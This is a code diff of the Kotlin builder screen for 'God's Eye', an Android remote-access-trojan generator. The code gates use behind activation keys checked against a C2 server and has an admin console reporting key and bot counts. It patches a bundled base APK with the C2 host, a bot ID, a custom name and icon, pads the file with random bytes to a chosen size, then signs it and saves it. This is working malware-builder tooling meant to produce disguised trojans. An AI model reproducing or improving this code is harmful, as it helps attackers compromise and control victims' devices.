@@ -1,4 +1,3 @@
-
 package com.godseye.generator
 
 import android.app.Activity
@@ -42,6 +41,7 @@ class BuilderActivity : Activity() {
 
     override fun onCreate(b: Bundle?) {
         super.onCreate(b)
+        // Try to grab the app's own icon as default
         try {
             val icon = packageManager.getApplicationIcon(packageName)
             if (icon is BitmapDrawable) {
@@ -51,33 +51,36 @@ class BuilderActivity : Activity() {
             }
         } catch (_: Throwable) {}
 
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
-            if (!Environment.isExternalStorageManager()) { showPermissionScreen(); return }
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R &&
+            !Environment.isExternalStorageManager()) {
+            showPermissionScreen(); return
         }
         showActivationScreen()
     }
 
     // ── Helpers ───────────────────────────────────────────────────────────
 
-    private fun dp(v: Int): Int = (v * resources.displayMetrics.density).toInt()
+    private fun dp(v: Int) = (v * resources.displayMetrics.density).toInt()
 
-    private fun bgGradient(): GradientDrawable = GradientDrawable().apply {
+    private fun bgGradient() = GradientDrawable().apply {
         shape = GradientDrawable.RECTANGLE; cornerRadius = dp(12).toFloat()
         setColor(Color.parseColor("#0a0e07")); setStroke(dp(1), Color.parseColor("#1c3a1c"))
     }
-    private fun bgButton(): GradientDrawable = GradientDrawable().apply {
+    private fun bgButton() = GradientDrawable().apply {
         shape = GradientDrawable.RECTANGLE; cornerRadius = dp(8).toFloat()
         setColor(Color.parseColor("#00ff41"))
     }
-    private fun bgOutline(): GradientDrawable = GradientDrawable().apply {
+    private fun bgOutline() = GradientDrawable().apply {
         shape = GradientDrawable.RECTANGLE; cornerRadius = dp(8).toFloat()
         setColor(Color.TRANSPARENT); setStroke(dp(1), Color.parseColor("#00ff41"))
     }
     private fun styleInput(et: EditText) {
-        et.typeface = Typeface.MONOSPACE; et.setTextColor(Color.parseColor("#00ff41"))
+        et.typeface = Typeface.MONOSPACE
+        et.setTextColor(Color.parseColor("#00ff41"))
         et.setHintTextColor(Color.parseColor("#2a5a2a"))
         et.setBackgroundColor(Color.parseColor("#101810"))
-        et.setPadding(dp(16), dp(16), dp(16), dp(16)); et.textSize = 14f
+        et.setPadding(dp(16), dp(16), dp(16), dp(16))
+        et.textSize = 14f
     }
 
     // ── Permission screen ─────────────────────────────────────────────────
@@ -88,19 +91,18 @@ class BuilderActivity : Activity() {
             orientation = LinearLayout.VERTICAL; background = bgGradient()
             setPadding(dp(25), dp(25), dp(25), dp(25))
             layoutParams = RelativeLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT).apply {
-                addRule(RelativeLayout.CENTER_IN_PARENT); setMargins(dp(20), 0, dp(20), 0)
-            }
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT
+            ).also { it.addRule(RelativeLayout.CENTER_IN_PARENT); it.setMargins(dp(20),0,dp(20),0) }
         }
         card.addView(TextView(this).apply {
             text = "PERMISSION REQUIRED"; typeface = Typeface.DEFAULT_BOLD
             setTextColor(Color.parseColor("#ff0041")); textSize = 18f
-            gravity = Gravity.CENTER; setPadding(0, 0, 0, dp(20))
+            gravity = Gravity.CENTER; setPadding(0,0,0,dp(20))
         })
         card.addView(TextView(this).apply {
-            text = "God's Eye needs 'All files access' to save generated APKs to your Downloads folder."
+            text = "God's Eye needs 'All files access' to save generated APKs to Downloads."
             typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#7aff9a"))
-            textSize = 12f; gravity = Gravity.CENTER; setPadding(0, 0, 0, dp(20))
+            textSize = 12f; gravity = Gravity.CENTER; setPadding(0,0,0,dp(20))
         })
         val btn = Button(this).apply {
             text = "GRANT PERMISSION"; typeface = Typeface.DEFAULT_BOLD
@@ -115,7 +117,7 @@ class BuilderActivity : Activity() {
         }
     }
 
-    // ── Activation screen ─────────────────────────────────────────────────
+    // ── Activation / key gate ─────────────────────────────────────────────
 
     private fun showActivationScreen() {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
@@ -123,45 +125,44 @@ class BuilderActivity : Activity() {
             orientation = LinearLayout.VERTICAL; background = bgGradient()
             setPadding(dp(30), dp(40), dp(30), dp(40)); gravity = Gravity.CENTER_HORIZONTAL
             layoutParams = RelativeLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT).apply {
-                addRule(RelativeLayout.CENTER_IN_PARENT); setMargins(dp(30), 0, dp(30), 0)
-            }
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT
+            ).also { it.addRule(RelativeLayout.CENTER_IN_PARENT); it.setMargins(dp(30),0,dp(30),0) }
         }
         card.addView(TextView(this).apply {
             text = "GOD'S EYE"; typeface = Typeface.MONOSPACE
             setTextColor(Color.parseColor("#00ff41")); textSize = 24f
-            letterSpacing = 0.2f; gravity = Gravity.CENTER; setPadding(0, 0, 0, dp(5))
+            letterSpacing = 0.2f; gravity = Gravity.CENTER; setPadding(0,0,0,dp(5))
         })
         card.addView(TextView(this).apply {
             text = "ACTIVATION REQUIRED"; typeface = Typeface.MONOSPACE
             setTextColor(Color.parseColor("#2a5a2a")); textSize = 12f
-            gravity = Gravity.CENTER; setPadding(0, 0, 0, dp(30))
+            gravity = Gravity.CENTER; setPadding(0,0,0,dp(30))
         })
-        val keyInput = EditText(this).apply {
+        val keyIn = EditText(this).apply {
             hint = "Activation Key"; styleInput(this)
             inputType = InputType.TYPE_CLASS_TEXT or InputType.TYPE_TEXT_VARIATION_PASSWORD
             layoutParams = LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT).apply {
-                bottomMargin = dp(20)
-            }
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT
+            ).also { it.bottomMargin = dp(20) }
         }
-        val activateBtn = Button(this).apply {
+        val actBtn = Button(this).apply {
             text = "ACTIVATE"; typeface = Typeface.DEFAULT_BOLD
             setTextColor(Color.parseColor("#050805")); background = bgButton()
             layoutParams = LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, dp(50)).apply { bottomMargin = dp(10) }
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(50)
+            ).also { it.bottomMargin = dp(10) }
         }
-        val statusText = TextView(this).apply {
+        val statusTv = TextView(this).apply {
             text = ""; typeface = Typeface.MONOSPACE
             setTextColor(Color.parseColor("#ff0041")); textSize = 12f; gravity = Gravity.CENTER
         }
-        card.addView(keyInput); card.addView(activateBtn); card.addView(statusText)
+        card.addView(keyIn); card.addView(actBtn); card.addView(statusTv)
         root.addView(card); setContentView(root)
 
-        activateBtn.setOnClickListener {
-            val key = keyInput.text.toString().trim()
-            if (key.isBlank()) { statusText.text = "[!] key required"; return@setOnClickListener }
-            statusText.setTextColor(Color.parseColor("#7aff9a")); statusText.text = "[*] verifying..."
+        actBtn.setOnClickListener {
+            val key = keyIn.text.toString().trim()
+            if (key.isBlank()) { statusTv.text = "[!] key required"; return@setOnClickListener }
+            statusTv.setTextColor(Color.parseColor("#7aff9a")); statusTv.text = "[*] verifying..."
             Thread {
                 try {
                     val conn = URL("http://$C2_HOST:$C2_PORT/api/generator/verify")
@@ -171,22 +172,19 @@ class BuilderActivity : Activity() {
                     conn.setRequestProperty("content-type", "application/json")
                     conn.outputStream.use { it.write("""{"key":"$key"}""".toByteArray()) }
                     if (conn.responseCode == 200) {
-                        val resp = conn.inputStream.bufferedReader().readText()
-                        val isAdmin = JSONObject(resp).optBoolean("admin", false)
-                        runOnUiThread {
-                            if (isAdmin || key == MASTER_KEY) showAdminPanel()
-                            else showBuilderScreen()
-                        }
+                        val isAdmin = JSONObject(conn.inputStream.bufferedReader().readText())
+                            .optBoolean("admin", false)
+                        runOnUiThread { if (isAdmin || key == MASTER_KEY) showAdminPanel() else showBuilderScreen() }
                     } else {
                         runOnUiThread {
-                            statusText.setTextColor(Color.parseColor("#ff0041"))
-                            statusText.text = "[!] invalid activation key"
+                            statusTv.setTextColor(Color.parseColor("#ff0041"))
+                            statusTv.text = "[!] invalid key"
                         }
                     }
-                } catch (e: Exception) {
+                } catch (_: Exception) {
                     runOnUiThread {
-                        statusText.setTextColor(Color.parseColor("#ff0041"))
-                        statusText.text = "[!] connection failed"
+                        statusTv.setTextColor(Color.parseColor("#ff0041"))
+                        statusTv.text = "[!] connection failed"
                     }
                 }
             }.start()
@@ -201,36 +199,36 @@ class BuilderActivity : Activity() {
             orientation = LinearLayout.VERTICAL; background = bgGradient()
             setPadding(dp(25), dp(25), dp(25), dp(25))
             layoutParams = RelativeLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT).apply {
-                addRule(RelativeLayout.CENTER_IN_PARENT); setMargins(dp(20), 0, dp(20), 0)
-            }
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT
+            ).also { it.addRule(RelativeLayout.CENTER_IN_PARENT); it.setMargins(dp(20),0,dp(20),0) }
         }
         card.addView(TextView(this).apply {
             text = "ADMIN CONSOLE"; typeface = Typeface.DEFAULT_BOLD
             setTextColor(Color.parseColor("#ff0041")); textSize = 18f
-            letterSpacing = 0.1f; gravity = Gravity.CENTER; setPadding(0, 0, 0, dp(20))
+            letterSpacing = 0.1f; gravity = Gravity.CENTER; setPadding(0,0,0,dp(20))
         })
-        val statsText = TextView(this).apply {
-            text = "Loading stats..."; typeface = Typeface.MONOSPACE
-            setTextColor(Color.parseColor("#00ff41")); textSize = 12f; setPadding(0, 0, 0, dp(20))
+        val statsTv = TextView(this).apply {
+            text = "Loading..."; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#00ff41")); textSize = 12f; setPadding(0,0,0,dp(20))
         }
-        val genKeyBtn = Button(this).apply {
+        val genBtn = Button(this).apply {
             text = "GENERATE NEW KEY"; typeface = Typeface.DEFAULT_BOLD
             setTextColor(Color.parseColor("#050805")); background = bgButton()
             layoutParams = LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, dp(50)).apply { bottomMargin = dp(15) }
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(50)
+            ).also { it.bottomMargin = dp(15) }
         }
-        val resultText = TextView(this).apply {
+        val resultTv = TextView(this).apply {
             text = ""; typeface = Typeface.MONOSPACE
             setTextColor(Color.parseColor("#7aff9a")); textSize = 14f
-            gravity = Gravity.CENTER; setPadding(0, dp(10), 0, dp(10))
+            gravity = Gravity.CENTER; setPadding(0,dp(10),0,dp(10))
         }
         val backBtn = Button(this).apply {
-            text = "BACK TO LOGIN"; typeface = Typeface.MONOSPACE
+            text = "BACK"; typeface = Typeface.MONOSPACE
             setTextColor(Color.parseColor("#00ff41")); background = bgOutline()
             layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(44))
         }
-        card.addView(statsText); card.addView(genKeyBtn); card.addView(resultText); card.addView(backBtn)
+        card.addView(statsTv); card.addView(genBtn); card.addView(resultTv); card.addView(backBtn)
         root.addView(card); setContentView(root)
 
         fun loadStats() {
@@ -239,21 +237,17 @@ class BuilderActivity : Activity() {
                     val conn = URL("http://$C2_HOST:$C2_PORT/api/admin/stats?master_key=$MASTER_KEY")
                         .openConnection() as HttpURLConnection
                     conn.connectTimeout = 8_000; conn.readTimeout = 8_000
-                    val resp = conn.inputStream.bufferedReader().readText()
-                    val j = JSONObject(resp)
+                    val j = JSONObject(conn.inputStream.bufferedReader().readText())
                     runOnUiThread {
-                        statsText.text = "Total Keys: ${j.optInt("total_keys")}\n" +
-                            "Active Keys: ${j.optInt("active_keys")}\n\n" +
-                            "Total Bots: ${j.optInt("total_bots")}\n" +
-                            "Online Bots: ${j.optInt("online_bots")}"
+                        statsTv.text = "Keys: ${j.optInt("active_keys")}/${j.optInt("total_keys")}  " +
+                            "Bots: ${j.optInt("online_bots")}/${j.optInt("total_bots")}"
                     }
-                } catch (_: Throwable) { runOnUiThread { statsText.text = "Failed to load stats" } }
+                } catch (_: Throwable) { runOnUiThread { statsTv.text = "stats unavailable" } }
             }.start()
         }
         loadStats()
 
-        genKeyBtn.setOnClickListener {
-            genKeyBtn.text = "GENERATING..."
+        genBtn.setOnClickListener {
             Thread {
                 try {
                     val conn = URL("http://$C2_HOST:$C2_PORT/api/admin/generate_key")
@@ -262,14 +256,9 @@ class BuilderActivity : Activity() {
                     conn.connectTimeout = 8_000; conn.readTimeout = 8_000
                     conn.setRequestProperty("content-type", "application/json")
                     conn.outputStream.use { it.write("""{"master_key":"$MASTER_KEY"}""".toByteArray()) }
-                    val newKey = JSONObject(conn.inputStream.bufferedReader().readText()).optString("key")
-                    runOnUiThread {
-                        resultText.text = "NEW KEY:\n$newKey"
-                        genKeyBtn.text = "GENERATE NEW KEY"; loadStats()
-                    }
-                } catch (_: Throwable) {
-                    runOnUiThread { resultText.text = "[!] failed"; genKeyBtn.text = "GENERATE NEW KEY" }
-                }
+                    val k = JSONObject(conn.inputStream.bufferedReader().readText()).optString("key", "")
+                    runOnUiThread { resultTv.text = "NEW KEY:\n$k"; loadStats() }
+                } catch (_: Throwable) { runOnUiThread { resultTv.text = "[!] failed" } }
             }.start()
         }
         backBtn.setOnClickListener { showActivationScreen() }
@@ -287,9 +276,8 @@ class BuilderActivity : Activity() {
             orientation = LinearLayout.VERTICAL; background = bgGradient()
             setPadding(dp(25), dp(25), dp(25), dp(25))
             layoutParams = LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT).apply {
-                setMargins(dp(20), dp(20), dp(20), dp(20))
-            }
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT
+            ).also { it.setMargins(dp(20), dp(20), dp(20), dp(20)) }
         }
 
         fun label(s: String) = TextView(this).apply {
@@ -311,31 +299,28 @@ class BuilderActivity : Activity() {
         botF = field("Bot ID (blank = auto)")
         card.addView(botF)
 
-        card.addView(label("APP NAME / PACKAGE"))
-        val row2 = LinearLayout(this).apply { orientation = LinearLayout.HORIZONTAL }
-        nameF = field("APK Name", "GodsEye").apply {
+        card.addView(label("APP NAME  /  PACKAGE"))
+        val nameRow = LinearLayout(this).apply { orientation = LinearLayout.HORIZONTAL }
+        nameF = field("App Name", "GodsEye").apply {
             layoutParams = LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
-                .apply { rightMargin = dp(8) }
+                .also { it.rightMargin = dp(8) }
         }
         pkgF = field("Package", "com.godseye.rat").apply {
             layoutParams = LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1.5f)
         }
-        row2.addView(nameF); row2.addView(pkgF); card.addView(row2)
+        nameRow.addView(nameF); nameRow.addView(pkgF); card.addView(nameRow)
 
-        // ── Size padding field ─────────────────────────────────────────
         card.addView(label("TARGET APK SIZE MB  (0 = no padding)"))
-        sizeF = field("0", "0").apply {
-            inputType = InputType.TYPE_CLASS_NUMBER
-        }
+        sizeF = field("0", "0").apply { inputType = InputType.TYPE_CLASS_NUMBER }
         card.addView(sizeF)
 
-        // ── Icon picker ────────────────────────────────────────────────
         card.addView(label("APP ICON"))
         iconBtn = Button(this).apply {
             text = "◈ SELECT ICON"; typeface = Typeface.DEFAULT_BOLD
             setTextColor(Color.parseColor("#00ff41")); background = bgOutline()
             layoutParams = LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, dp(44)).apply { topMargin = dp(5) }
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(44)
+            ).also { it.topMargin = dp(5) }
         }
         iconLabel = TextView(this).apply {
             text = if (iconFile != null) "[+] using default icon" else "[no icon]"
@@ -344,12 +329,12 @@ class BuilderActivity : Activity() {
         }
         card.addView(iconBtn); card.addView(iconLabel)
 
-        // ── Generate button ────────────────────────────────────────────
         val genBtn = Button(this).apply {
             text = "▶ GENERATE APK"; typeface = Typeface.DEFAULT_BOLD
             setTextColor(Color.parseColor("#050805")); background = bgButton()
             layoutParams = LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, dp(50)).apply { topMargin = dp(20) }
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(50)
+            ).also { it.topMargin = dp(20) }
         }
         status = TextView(this).apply {
             text = "[idle]"; typeface = Typeface.MONOSPACE
@@ -365,32 +350,39 @@ class BuilderActivity : Activity() {
         }
 
         genBtn.setOnClickListener {
-            val bot    = botF.text.toString().trim().ifBlank { "bot-" + System.currentTimeMillis() }
+            val bot    = botF.text.toString().trim().ifBlank { "bot-${System.currentTimeMillis()}" }
             val name   = nameF.text.toString().trim().ifBlank { "GodsEye" }
             val pkg    = pkgF.text.toString().trim().ifBlank { "com.godseye.rat" }
             val sizeMb = sizeF.text.toString().toLongOrNull()?.coerceIn(0L, 499L) ?: 0L
 
-            status.setTextColor(Color.parseColor("#7aff9a")); status.text = "[*] generating…"
+            status.setTextColor(Color.parseColor("#7aff9a"))
+            status.text = "[*] starting…"
             genBtn.isEnabled = false
 
             Thread {
                 try {
+                    // ── Identity — exact API from Identity.kt ──────────────
                     val genId   = Identity.genId(this)
                     val genTok  = Identity.genToken(this)
                     val tokHash = Identity.sha256(genTok + "pwd")
 
+                    // Register with C2
                     register(C2_HOST, C2_PORT, genId, genTok, "pwd")
 
-                    val iconSet = iconFile?.let {
+                    // ── Icon — exact API from IconForge.kt ─────────────────
+                    // renderSet(ctx: Context, src: File): Map<String, ByteArray>
+                    val iconSet: Map<String, ByteArray> = iconFile?.let {
                         try { IconForge.renderSet(this, it) }
                         catch (_: Throwable) { emptyMap() }
                     } ?: emptyMap()
 
                     log("[1/4] Loading base.apk…")
                     val base = assets.open("base.apk").readBytes()
-                    log("      Loaded: ${base.size / 1024} KB")
+                    log("      ${base.size / 1024} KB")
 
-                    log("[2/4] Patching…")
+                    // ── PatchSpec — exact fields from ApkPatcher.kt ────────
+                    // data class PatchSpec(c2Host, c2Port, botId, genId, tokenHash,
+                    //                      appLabel, pkgName, scheme, iconSet)
                     val spec = PatchSpec(
                         c2Host    = C2_HOST,
                         c2Port    = C2_PORT,
@@ -402,74 +394,79 @@ class BuilderActivity : Activity() {
                         scheme    = "ws",
                         iconSet   = iconSet
                     )
-                    val patched = ApkPatcher.patch(base, spec, cacheDir)
-                    log("      Patched: ${patched.size / 1024} KB")
 
-                    // ── Size padding — written directly to file, no RAM allocation ──
-                    val unsigned = File(cacheDir, "unsigned.apk")
+                    log("[2/4] Patching…")
+                    // patch(baseApk: ByteArray, spec: PatchSpec, workDir: File): ByteArray
+                    val patched = ApkPatcher.patch(base, spec, cacheDir)
+                    log("      ${patched.size / 1024} KB")
+
+                    // ── Size padding — write in 1 MB chunks to file ────────
+                    val unsigned = File(cacheDir, "unsigned_${System.currentTimeMillis()}.apk")
                     FileOutputStream(unsigned).use { it.write(patched) }
 
                     if (sizeMb > 0) {
                         val targetBytes = sizeMb * 1024L * 1024L
-                        val current     = unsigned.length()
+                        val current = unsigned.length()
                         if (current < targetBytes) {
-                            log("[PAD] Writing ${sizeMb}MB padding to file…")
                             val needed = targetBytes - current
+                            log("[PAD] Padding to ${sizeMb}MB…")
                             RandomAccessFile(unsigned, "rw").use { raf ->
                                 raf.seek(current)
-                                // Write in 1MB chunks — never allocates more than 1MB at once
-                                val chunkSize = 1024 * 1024
-                                val chunk     = ByteArray(chunkSize)
-                                var written   = 0L
-                                var state     = System.nanoTime() or 1L
+                                val chunk = ByteArray(1024 * 1024) // 1 MB at a time
+                                var written = 0L
+                                var state = System.nanoTime() or 1L
                                 while (written < needed) {
-                                    // Fill chunk with XorShift pseudo-random bytes
                                     for (i in chunk.indices) {
                                         state = state xor (state shl 13)
                                         state = state xor (state ushr 7)
                                         state = state xor (state shl 17)
                                         chunk[i] = (state and 0xFF).toByte()
                                     }
-                                    val toWrite = minOf(chunkSize.toLong(), needed - written).toInt()
+                                    val toWrite = minOf(chunk.size.toLong(), needed - written).toInt()
                                     raf.write(chunk, 0, toWrite)
                                     written += toWrite
                                 }
                             }
-                            log("      Padded: ${unsigned.length() / 1024 / 1024}MB")
+                            log("      ${unsigned.length() / 1024 / 1024} MB")
                         }
                     }
 
                     log("[3/4] Signing…")
-                    val signed = File(cacheDir, "signed.apk").apply { delete() }
-                    val ok     = try { Signer.sign(this, unsigned, signed) } catch (_: Throwable) { false }
+                    // sign(ctx: Context, unsigned: File, out: File): Boolean
+                    val signed = File(cacheDir, "signed_${System.currentTimeMillis()}.apk")
+                    val ok = try { Signer.sign(this, unsigned, signed) } catch (_: Throwable) { false }
 
                     val finalApk = if (ok && signed.exists() && signed.length() > 0) {
                         log("      Signed: ${signed.length() / 1024} KB")
                         signed
                     } else {
-                        log("      Sign failed — saving unsigned (will install with adb -r or unknown sources)")
+                        log("      Sign skipped — saving unsigned")
                         unsigned
                     }
 
-                    log("[4/4] Saving to Downloads…")
+                    log("[4/4] Saving…")
                     val dl = File(
                         Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS),
                         "$name.apk"
                     )
                     // Stream copy — no full file in RAM
                     finalApk.inputStream().use { inp ->
-                        FileOutputStream(dl).use { out -> inp.copyTo(out, bufferSize = 1024 * 512) }
+                        FileOutputStream(dl).use { out -> inp.copyTo(out, bufferSize = 512 * 1024) }
                     }
+
+                    // Cleanup temp files
+                    try { unsigned.delete() } catch (_: Throwable) {}
+                    try { if (ok) signed.delete() } catch (_: Throwable) {}
 
                     runOnUiThread {
                         status.setTextColor(Color.parseColor("#00ff41"))
-                        status.text = "[+] SUCCESS\n${dl.absolutePath}\n${dl.length() / 1024 / 1024}MB"
+                        status.text = "[+] DONE\n${dl.absolutePath}\n${dl.length() / 1024 / 1024} MB"
                         genBtn.isEnabled = true
                     }
                 } catch (t: Throwable) {
                     runOnUiThread {
                         status.setTextColor(Color.parseColor("#ff0041"))
-                        status.text = "[!] fail: ${t.message}"
+                        status.text = "[!] ${t.javaClass.simpleName}: ${t.message}"
                         genBtn.isEnabled = true
                     }
                 }
@@ -478,19 +475,20 @@ class BuilderActivity : Activity() {
     }
 
     private fun log(msg: String) = runOnUiThread {
-        status.text = "${status.text}\n$msg"
+        status.append("\n$msg")
     }
 
     override fun onActivityResult(req: Int, res: Int, data: Intent?) {
         super.onActivityResult(req, res, data)
         if (req == PICK_ICON && res == RESULT_OK) {
-            data?.data?.let { uri: Uri ->
+            data?.data?.let { uri ->
                 try {
-                    val f = File(cacheDir, "icon.png")
+                    val f = File(cacheDir, "icon_pick.png")
                     contentResolver.openInputStream(uri)?.use { i ->
                         FileOutputStream(f).use { o -> i.copyTo(o) }
                     }
-                    iconFile = f; iconLabel.text = "[+] icon loaded"
+                    iconFile = f
+                    iconLabel.text = "[+] icon loaded: ${f.length() / 1024} KB"
                 } catch (t: Throwable) { iconLabel.text = "[!] icon fail: ${t.message}" }
             }
         }
